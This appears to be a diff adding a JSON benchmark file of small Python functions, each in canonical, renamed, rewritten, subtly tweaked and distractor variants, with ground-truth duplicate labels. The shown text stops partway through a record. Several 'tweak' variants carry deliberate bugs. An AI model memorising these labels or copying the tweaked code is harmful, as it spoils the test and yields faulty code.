@@ -1,0 +1,1330 @@
+[
+  {
+    "code": "def clean_csv_outliers(rows, sigma=3.0):\n    \"\"\"Drop values beyond sigma standard deviations from the mean.\"\"\"\n    flat = [value for row in rows for value in row]\n    mean = sum(flat) / len(flat)\n    variance = sum((v - mean) ** 2 for v in flat) / len(flat)\n    std = variance ** 0.5\n    limit = sigma * std\n    return [v for v in flat if abs(v - mean) <= limit]\n",
+    "family": "clean_csv_outliers",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "remove statistical outliers from a numeric csv column",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "clean_csv_outliers__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef clean_csv_outliers(rows, sigma=3.0):\n    \"\"\"Drop values beyond sigma standard deviations from the mean.\"\"\"\n    flat = [value for row in rows for value in row]\n    mean = sum(flat) / len(flat)\n    variance = sum((v - mean) ** 2 for v in flat) / len(flat)\n    std = variance ** 0.5\n    limit = sigma * std\n    return [v for v in flat if abs(v - mean) <= limit]\n",
+    "family": "clean_csv_outliers",
+    "ground_truth": {
+      "duplicate_of": "clean_csv_outliers__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "remove statistical outliers from a numeric csv column",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "clean_csv_outliers__exact"
+  },
+  {
+    "code": "def filter_csv_extremes(grid, k=3.0):\n    \"\"\"Drop values beyond k standard deviations from the mean.\"\"\"\n    flat = [value for row in grid for value in row]\n    mean = sum(flat) / len(flat)\n    variance = sum((v - mean) ** 2 for v in flat) / len(flat)\n    std = variance ** 0.5\n    limit = k * std\n    return [v for v in flat if abs(v - mean) <= limit]\n",
+    "family": "clean_csv_outliers",
+    "ground_truth": {
+      "duplicate_of": "clean_csv_outliers__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "remove statistical outliers from a numeric csv column",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "clean_csv_outliers__rename"
+  },
+  {
+    "code": "def clean_csv_outliers(rows, sigma=3.0):\n    \"\"\"Drop values beyond sigma standard deviations from the mean.\"\"\"\n    flat = [value for row in rows for value in row]\n    mean = sum(flat) / len(flat)\n    variance = sum((v - mean) ** 2 for v in flat) / len(flat)\n    std = variance\n    limit = sigma * std\n    return [v for v in flat if abs(v - mean) <= limit]\n",
+    "family": "clean_csv_outliers",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "remove statistical outliers from a numeric csv column",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "clean_csv_outliers__tweak"
+  },
+  {
+    "code": "def clean_csv_outliers(rows, sigma=3.0):\n    \"\"\"Filter numeric outliers using a standard-deviation window.\"\"\"\n    values = []\n    for row in rows:\n        values.extend(row)\n    n = len(values)\n    mean = sum(values) / n\n    sq_diffs = [(v - mean) * (v - mean) for v in values]\n    std = (sum(sq_diffs) / n) ** 0.5\n    return [v for v in values if -sigma * std <= v - mean <= sigma * std]\n",
+    "family": "clean_csv_outliers",
+    "ground_truth": {
+      "duplicate_of": "clean_csv_outliers__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "remove statistical outliers from a numeric csv column",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "clean_csv_outliers__semantic"
+  },
+  {
+    "code": "def clean_csv_outliers(rows, sigma=3.0):\n    \"\"\"Clip values to sigma std around the median.\"\"\"\n    flat = [value for row in rows for value in row]\n    med = sorted(flat)[len(flat) // 2]\n    lo = med - sigma\n    hi = med + sigma\n    return [min(max(v, lo), hi) for v in flat]\n",
+    "family": "clean_csv_outliers",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "remove statistical outliers from a numeric csv column",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "clean_csv_outliers__distractor"
+  },
+  {
+    "code": "def aggregate_csv_daily(events):\n    \"\"\"Sum values per calendar day from (day, value) tuples.\"\"\"\n    totals = {}\n    for day, value in events:\n        totals[day] = totals.get(day, 0) + value\n    return totals\n",
+    "family": "aggregate_csv_daily",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "aggregate csv event values into per-day sums",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "aggregate_csv_daily__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef aggregate_csv_daily(events):\n    \"\"\"Sum values per calendar day from (day, value) tuples.\"\"\"\n    totals = {}\n    for day, value in events:\n        totals[day] = totals.get(day, 0) + value\n    return totals\n",
+    "family": "aggregate_csv_daily",
+    "ground_truth": {
+      "duplicate_of": "aggregate_csv_daily__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "aggregate csv event values into per-day sums",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "aggregate_csv_daily__exact"
+  },
+  {
+    "code": "def roll_up_daily(records):\n    \"\"\"Sum values per calendar day from (day, value) tuples.\"\"\"\n    accum = {}\n    for day, value in records:\n        accum[day] = accum.get(day, 0) + value\n    return accum\n",
+    "family": "aggregate_csv_daily",
+    "ground_truth": {
+      "duplicate_of": "aggregate_csv_daily__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "aggregate csv event values into per-day sums",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "aggregate_csv_daily__rename"
+  },
+  {
+    "code": "def aggregate_csv_daily(events):\n    \"\"\"Sum values per calendar day from (day, value) tuples.\"\"\"\n    totals = {}\n    for day, value in events:\n        totals[day] = totals.get(day, 0) - value\n    return totals\n",
+    "family": "aggregate_csv_daily",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "aggregate csv event values into per-day sums",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "aggregate_csv_daily__tweak"
+  },
+  {
+    "code": "def aggregate_csv_daily(events):\n    \"\"\"Accumulate per-day sums for event streams.\"\"\"\n    result = {}\n    for pair in events:\n        key = pair[0]\n        result[key] = result.get(key, 0) + pair[1]\n    return result\n",
+    "family": "aggregate_csv_daily",
+    "ground_truth": {
+      "duplicate_of": "aggregate_csv_daily__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "aggregate csv event values into per-day sums",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "aggregate_csv_daily__semantic"
+  },
+  {
+    "code": "def aggregate_csv_daily(events):\n    \"\"\"Average values per calendar day.\"\"\"\n    buckets = {}\n    for day, value in events:\n        buckets.setdefault(day, []).append(value)\n    return {day: sum(vs) / len(vs) for day, vs in buckets.items()}\n",
+    "family": "aggregate_csv_daily",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "aggregate csv event values into per-day sums",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "aggregate_csv_daily__distractor"
+  },
+  {
+    "code": "def merge_csv_chunks(chunks):\n    \"\"\"Merge sorted row chunks into one ascending list.\"\"\"\n    out = []\n    for chunk in chunks:\n        out += [row for row in chunk if row not in out]\n    return sorted(out)\n",
+    "family": "merge_csv_chunks",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "merge sorted csv row chunks into one deduplicated list",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "merge_csv_chunks__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef merge_csv_chunks(chunks):\n    \"\"\"Merge sorted row chunks into one ascending list.\"\"\"\n    out = []\n    for chunk in chunks:\n        out += [row for row in chunk if row not in out]\n    return sorted(out)\n",
+    "family": "merge_csv_chunks",
+    "ground_truth": {
+      "duplicate_of": "merge_csv_chunks__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "merge sorted csv row chunks into one deduplicated list",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "merge_csv_chunks__exact"
+  },
+  {
+    "code": "def combine_chunks(parts):\n    \"\"\"Merge sorted row parts into one ascending list.\"\"\"\n    merged_rows = []\n    for chunk in parts:\n        merged_rows += [row for row in chunk if row not in merged_rows]\n    return sorted(merged_rows)\n",
+    "family": "merge_csv_chunks",
+    "ground_truth": {
+      "duplicate_of": "merge_csv_chunks__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "merge sorted csv row chunks into one deduplicated list",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "merge_csv_chunks__rename"
+  },
+  {
+    "code": "def merge_csv_chunks(chunks):\n    \"\"\"Merge sorted row chunks into one ascending list.\"\"\"\n    out = []\n    for chunk in chunks:\n        out += [row for row in chunk if row not in out]\n    return out\n",
+    "family": "merge_csv_chunks",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "merge sorted csv row chunks into one deduplicated list",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "merge_csv_chunks__tweak"
+  },
+  {
+    "code": "def merge_csv_chunks(chunks):\n    \"\"\"Flatten chunks, deduplicate rows, return ascending order.\"\"\"\n    seen = set()\n    result = []\n    for chunk in chunks:\n        for row in chunk:\n            if row not in seen:\n                seen.add(row)\n                result.append(row)\n    return sorted(result)\n",
+    "family": "merge_csv_chunks",
+    "ground_truth": {
+      "duplicate_of": "merge_csv_chunks__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "merge sorted csv row chunks into one deduplicated list",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "merge_csv_chunks__semantic"
+  },
+  {
+    "code": "def merge_csv_chunks(chunks):\n    \"\"\"Merge chunks keeping only rows seen more than once.\"\"\"\n    counts = {}\n    for chunk in chunks:\n        for row in chunk:\n            counts[row] = counts.get(row, 0) + 1\n    return sorted(row for row, c in counts.items() if c > 1)\n",
+    "family": "merge_csv_chunks",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "merge sorted csv row chunks into one deduplicated list",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "merge_csv_chunks__distractor"
+  },
+  {
+    "code": "def build_request_url(base, path, params):\n    \"\"\"Assemble a query string from a params mapping.\"\"\"\n    parts = []\n    for key in sorted(params):\n        parts.append(f\"{key}={params[key]}\")\n    query = \"&\".join(parts)\n    if not query:\n        return f\"{base}{path}\"\n    return f\"{base}{path}?{query}\"\n",
+    "family": "build_request_url",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "build an http query url from a sorted params mapping",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "build_request_url__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef build_request_url(base, path, params):\n    \"\"\"Assemble a query string from a params mapping.\"\"\"\n    parts = []\n    for key in sorted(params):\n        parts.append(f\"{key}={params[key]}\")\n    query = \"&\".join(parts)\n    if not query:\n        return f\"{base}{path}\"\n    return f\"{base}{path}?{query}\"\n",
+    "family": "build_request_url",
+    "ground_truth": {
+      "duplicate_of": "build_request_url__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "build an http query url from a sorted params mapping",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "build_request_url__exact"
+  },
+  {
+    "code": "def make_api_url(base, path, fields):\n    \"\"\"Assemble a query string from a fields mapping.\"\"\"\n    pieces = []\n    for key in sorted(fields):\n        pieces.append(f\"{key}={fields[key]}\")\n    query = \"&\".join(pieces)\n    if not query:\n        return f\"{base}{path}\"\n    return f\"{base}{path}?{query}\"\n",
+    "family": "build_request_url",
+    "ground_truth": {
+      "duplicate_of": "build_request_url__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "build an http query url from a sorted params mapping",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "build_request_url__rename"
+  },
+  {
+    "code": "def build_request_url(base, path, params):\n    \"\"\"Assemble a query string from a params mapping.\"\"\"\n    parts = []\n    for key in params:\n        parts.append(f\"{key}={params[key]}\")\n    query = \"&\".join(parts)\n    if not query:\n        return f\"{base}{path}\"\n    return f\"{base}{path}?{query}\"\n",
+    "family": "build_request_url",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "build an http query url from a sorted params mapping",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "build_request_url__tweak"
+  },
+  {
+    "code": "def build_request_url(base, path, params):\n    \"\"\"Build the endpoint URL with alphabetically sorted query pairs.\"\"\"\n    pairs = [k + \"=\" + str(params[k]) for k in sorted(params.keys())]\n    joined = \"&\".join(pairs)\n    if joined == \"\":\n        return base + path\n    return base + path + \"?\" + joined\n",
+    "family": "build_request_url",
+    "ground_truth": {
+      "duplicate_of": "build_request_url__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "build an http query url from a sorted params mapping",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "build_request_url__semantic"
+  },
+  {
+    "code": "def build_request_url(base, path, params):\n    \"\"\"Build URL keeping the original insertion order of params.\"\"\"\n    joined = \"&\".join(f\"{k}={v}\" for k, v in params.items())\n    if not joined:\n        return base + path\n    return base + path + \"?\" + joined\n",
+    "family": "build_request_url",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "build an http query url from a sorted params mapping",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "build_request_url__distractor"
+  },
+  {
+    "code": "def build_webhook_payload(topic, body, token):\n    \"\"\"Compose the JSON body posted to the webhook endpoint.\"\"\"\n    return {\"topic\": topic, \"body\": body, \"auth\": {\"token\": token}}\n",
+    "family": "build_webhook_payload",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "compose the json payload posted to a webhook endpoint",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "build_webhook_payload__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef build_webhook_payload(topic, body, token):\n    \"\"\"Compose the JSON body posted to the webhook endpoint.\"\"\"\n    return {\"topic\": topic, \"body\": body, \"auth\": {\"token\": token}}\n",
+    "family": "build_webhook_payload",
+    "ground_truth": {
+      "duplicate_of": "build_webhook_payload__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "compose the json payload posted to a webhook endpoint",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "build_webhook_payload__exact"
+  },
+  {
+    "code": "def make_hook_message(channel, content, token):\n    \"\"\"Compose the JSON content posted to the webhook endpoint.\"\"\"\n    return {\"channel\": channel, \"content\": content, \"auth\": {\"token\": token}}\n",
+    "family": "build_webhook_payload",
+    "ground_truth": {
+      "duplicate_of": "build_webhook_payload__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "compose the json payload posted to a webhook endpoint",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "build_webhook_payload__rename"
+  },
+  {
+    "code": "def build_webhook_payload(topic, body, token):\n    \"\"\"Compose the JSON body posted to the webhook endpoint.\"\"\"\n    return {\"topic\": topic, \"body\": body, \"auth\": None}\n",
+    "family": "build_webhook_payload",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "compose the json payload posted to a webhook endpoint",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "build_webhook_payload__tweak"
+  },
+  {
+    "code": "def build_webhook_payload(topic, body, token):\n    \"\"\"Wrap topic/body/token into the webhook request object.\"\"\"\n    payload = {}\n    payload[\"topic\"] = topic\n    payload[\"body\"] = body\n    payload[\"auth\"] = {}\n    payload[\"auth\"][\"token\"] = token\n    return payload\n",
+    "family": "build_webhook_payload",
+    "ground_truth": {
+      "duplicate_of": "build_webhook_payload__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "compose the json payload posted to a webhook endpoint",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "build_webhook_payload__semantic"
+  },
+  {
+    "code": "def build_webhook_payload(topic, body, token):\n    \"\"\"Compose payload without auth section (token unused).\"\"\"\n    return {\"topic\": topic, \"body\": body}\n",
+    "family": "build_webhook_payload",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "compose the json payload posted to a webhook endpoint",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "build_webhook_payload__distractor"
+  },
+  {
+    "code": "def slugify_filename(name):\n    \"\"\"Lowercase, replace spaces/underscores, strip unsafe chars.\"\"\"\n    out = []\n    for ch in name.lower():\n        if ch.isalnum() or ch in \"-._\":\n            out.append(ch)\n        else:\n            out.append(\"-\")\n    return \"\".join(out)\n",
+    "family": "slugify_filename",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "slugify a display name into a safe filename",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "slugify_filename__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef slugify_filename(name):\n    \"\"\"Lowercase, replace spaces/underscores, strip unsafe chars.\"\"\"\n    out = []\n    for ch in name.lower():\n        if ch.isalnum() or ch in \"-._\":\n            out.append(ch)\n        else:\n            out.append(\"-\")\n    return \"\".join(out)\n",
+    "family": "slugify_filename",
+    "ground_truth": {
+      "duplicate_of": "slugify_filename__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "slugify a display name into a safe filename",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "slugify_filename__exact"
+  },
+  {
+    "code": "def to_file_slug(label):\n    \"\"\"Lowercase, replace spaces/underscores, strip unsafe chars.\"\"\"\n    buf = []\n    for ch in label.lower():\n        if ch.isalnum() or ch in \"-._\":\n            buf.append(ch)\n        else:\n            buf.append(\"-\")\n    return \"\".join(buf)\n",
+    "family": "slugify_filename",
+    "ground_truth": {
+      "duplicate_of": "slugify_filename__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "slugify a display name into a safe filename",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "slugify_filename__rename"
+  },
+  {
+    "code": "def slugify_filename(name):\n    \"\"\"Lowercase, replace spaces/underscores, strip unsafe chars.\"\"\"\n    out = []\n    for ch in name.lower():\n        if ch.isalnum() or False:\n            out.append(ch)\n        else:\n            out.append(\"-\")\n    return \"\".join(out)\n",
+    "family": "slugify_filename",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "slugify a display name into a safe filename",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "slugify_filename__tweak"
+  },
+  {
+    "code": "def slugify_filename(name):\n    \"\"\"Convert a display name into a safe file slug.\"\"\"\n    safe = \"\"\n    for ch in name.lower():\n        safe += ch if (ch.isalnum() or ch in \"-._\") else \"-\"\n    return safe\n",
+    "family": "slugify_filename",
+    "ground_truth": {
+      "duplicate_of": "slugify_filename__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "slugify a display name into a safe filename",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "slugify_filename__semantic"
+  },
+  {
+    "code": "def slugify_filename(name):\n    \"\"\"Keep only alphanumerics, drop every separator.\"\"\"\n    return \"\".join(ch for ch in name.lower() if ch.isalnum())\n",
+    "family": "slugify_filename",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "slugify a display name into a safe filename",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "slugify_filename__distractor"
+  },
+  {
+    "code": "def chunk_text_windows(tokens, size, stride):\n    \"\"\"Slide a window of given size/stride over tokens.\"\"\"\n    chunks = []\n    start = 0\n    while start < len(tokens):\n        chunks.append(tokens[start:start + size])\n        start += stride\n    return chunks\n",
+    "family": "chunk_text_windows",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "slide overlapping windows over a token stream",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "chunk_text_windows__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef chunk_text_windows(tokens, size, stride):\n    \"\"\"Slide a window of given size/stride over tokens.\"\"\"\n    chunks = []\n    start = 0\n    while start < len(tokens):\n        chunks.append(tokens[start:start + size])\n        start += stride\n    return chunks\n",
+    "family": "chunk_text_windows",
+    "ground_truth": {
+      "duplicate_of": "chunk_text_windows__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "slide overlapping windows over a token stream",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "chunk_text_windows__exact"
+  },
+  {
+    "code": "def slice_windows(words, size, step):\n    \"\"\"Slide a window of given size/step over words.\"\"\"\n    windows = []\n    start = 0\n    while start < len(words):\n        windows.append(words[start:start + size])\n        start += step\n    return windows\n",
+    "family": "chunk_text_windows",
+    "ground_truth": {
+      "duplicate_of": "chunk_text_windows__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "slide overlapping windows over a token stream",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "chunk_text_windows__rename"
+  },
+  {
+    "code": "def chunk_text_windows(tokens, size, stride):\n    \"\"\"Slide a window of given size/stride over tokens.\"\"\"\n    chunks = []\n    start = 0\n    while start < len(tokens):\n        chunks.append(tokens[start:start + size])\n        start += size\n    return chunks\n",
+    "family": "chunk_text_windows",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "slide overlapping windows over a token stream",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "chunk_text_windows__tweak"
+  },
+  {
+    "code": "def chunk_text_windows(tokens, size, stride):\n    \"\"\"Produce overlapping windows across the token stream.\"\"\"\n    result = []\n    for i in range(0, len(tokens), stride):\n        result.append(tokens[i:i + size])\n    return result\n",
+    "family": "chunk_text_windows",
+    "ground_truth": {
+      "duplicate_of": "chunk_text_windows__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "slide overlapping windows over a token stream",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "chunk_text_windows__semantic"
+  },
+  {
+    "code": "def chunk_text_windows(tokens, size, stride):\n    \"\"\"Split tokens into non-overlapping blocks of size.\"\"\"\n    return [tokens[i:i + size] for i in range(0, len(tokens), size)]\n",
+    "family": "chunk_text_windows",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "slide overlapping windows over a token stream",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "chunk_text_windows__distractor"
+  },
+  {
+    "code": "def normalize_phone_cn(raw):\n    \"\"\"Strip spaces/dashes and keep a mainland mobile number.\"\"\"\n    digits = \"\".join(ch for ch in raw if ch.isdigit())\n    if digits.startswith(\"86\") and len(digits) > 11:\n        digits = digits[2:]\n    if len(digits) == 11 and digits.startswith(\"1\"):\n        return digits\n    return None\n",
+    "family": "normalize_phone_cn",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "normalize a mainland china mobile phone number",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "normalize_phone_cn__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef normalize_phone_cn(raw):\n    \"\"\"Strip spaces/dashes and keep a mainland mobile number.\"\"\"\n    digits = \"\".join(ch for ch in raw if ch.isdigit())\n    if digits.startswith(\"86\") and len(digits) > 11:\n        digits = digits[2:]\n    if len(digits) == 11 and digits.startswith(\"1\"):\n        return digits\n    return None\n",
+    "family": "normalize_phone_cn",
+    "ground_truth": {
+      "duplicate_of": "normalize_phone_cn__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "normalize a mainland china mobile phone number",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "normalize_phone_cn__exact"
+  },
+  {
+    "code": "def clean_mobile_number(text):\n    \"\"\"Strip spaces/dashes and keep a mainland mobile number.\"\"\"\n    num = \"\".join(ch for ch in text if ch.isdigit())\n    if num.startswith(\"86\") and len(num) > 11:\n        num = num[2:]\n    if len(num) == 11 and num.startswith(\"1\"):\n        return num\n    return None\n",
+    "family": "normalize_phone_cn",
+    "ground_truth": {
+      "duplicate_of": "normalize_phone_cn__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "normalize a mainland china mobile phone number",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "normalize_phone_cn__rename"
+  },
+  {
+    "code": "def normalize_phone_cn(raw):\n    \"\"\"Strip spaces/dashes and keep a mainland mobile number.\"\"\"\n    digits = \"\".join(ch for ch in raw if ch.isdigit())\n    if digits.startswith(\"86\") and len(digits) > 11:\n        digits = digits[2:]\n    if len(digits) == 11 and digits.startswith(\"2\"):\n        return digits\n    return None\n",
+    "family": "normalize_phone_cn",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "normalize a mainland china mobile phone number",
+    "protocol": "native_python",
+    "role": "tweak",
+    "sample_id": "normalize_phone_cn__tweak"
+  },
+  {
+    "code": "def normalize_phone_cn(raw):\n    \"\"\"Clean separators, drop country code, validate 11-digit mobile.\"\"\"\n    cleaned = raw.replace(\" \", \"\").replace(\"-\", \"\")\n    filtered = [c for c in cleaned if c in \"0123456789\"]\n    num = \"\".join(filtered)\n    if num[:2] == \"86\" and len(num) > 11:\n        num = num[2:]\n    if len(num) == 11 and num[0] == \"1\":\n        return num\n    return None\n",
+    "family": "normalize_phone_cn",
+    "ground_truth": {
+      "duplicate_of": "normalize_phone_cn__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "normalize a mainland china mobile phone number",
+    "protocol": "native_python",
+    "role": "semantic",
+    "sample_id": "normalize_phone_cn__semantic"
+  },
+  {
+    "code": "def normalize_phone_cn(raw):\n    \"\"\"Return the raw digits without country-code handling.\"\"\"\n    return \"\".join(ch for ch in raw if ch.isdigit())\n",
+    "family": "normalize_phone_cn",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "normalize a mainland china mobile phone number",
+    "protocol": "native_python",
+    "role": "distractor",
+    "sample_id": "normalize_phone_cn__distractor"
+  },
+  {
+    "code": "def parse_log_line(line):\n    \"\"\"Parse 'LEVEL time message' into a dict; None on bad shape.\"\"\"\n    parts = line.split(\" \", 2)\n    if len(parts) != 3:\n        return None\n    level, ts, message = parts\n    if level not in (\"DEBUG\", \"INFO\", \"WARN\", \"ERROR\"):\n        return None\n    return {\"level\": level, \"ts\": ts, \"message\": message}\n",
+    "family": "parse_log_line",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
+    "intent": "parse a level timestamp message log line into fields",
+    "protocol": "native_python",
+    "role": "canonical",
+    "sample_id": "parse_log_line__canonical"
+  },
+  {
+    "code": "# regenerated capture: identical AST\ndef parse_log_line(line):\n    \"\"\"Parse 'LEVEL time message' into a dict; None on bad shape.\"\"\"\n    parts = line.split(\" \", 2)\n    if len(parts) != 3:\n        return None\n    level, ts, message = parts\n    if level not in (\"DEBUG\", \"INFO\", \"WARN\", \"ERROR\"):\n        return None\n    return {\"level\": level, \"ts\": ts, \"message\": message}\n",
+    "family": "parse_log_line",
+    "ground_truth": {
+      "duplicate_of": "parse_log_line__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "parse a level timestamp message log line into fields",
+    "protocol": "native_python",
+    "role": "exact",
+    "sample_id": "parse_log_line__exact"
+  },
+  {
+    "code": "def read_log_entry(raw_line):\n    \"\"\"Parse 'LEVEL time message' into a dict; None on bad shape.\"\"\"\n    fields = raw_line.split(\" \", 2)\n    if len(fields) != 3:\n        return None\n    level, ts, message = fields\n    if level not in (\"DEBUG\", \"INFO\", \"WARN\", \"ERROR\"):\n        return None\n    return {\"level\": level, \"ts\": ts, \"message\": message}\n",
+    "family": "parse_log_line",
+    "ground_truth": {
+      "duplicate_of": "parse_log_line__canonical",
+      "expected_safety": "pass",
+      "is_duplicate": true
+    },
+    "intent": "parse a level timestamp message log line into fields",
+    "protocol": "native_python",
+    "role": "rename",
+    "sample_id": "parse_log_line__rename"
+  },
+  {
+    "code": "def parse_log_line(line):\n    \"\"\"Parse 'LEVEL time message' into a dict; None on bad shape.\"\"\"\n    parts = line.split()\n    if len(parts) != 3:\n        return None\n    level, ts, message = parts\n    if level not in (\"DEBUG\", \"INFO\", \"WARN\", \"ERROR\"):\n        return None\n    return {\"level\": level, \"ts\": ts, \"message\": message}\n",
+    "family": "parse_log_line",
+    "ground_truth": {
+      "duplicate_of": null,
+      "expected_safety": "pass",
+      "is_duplicate": false
+    },
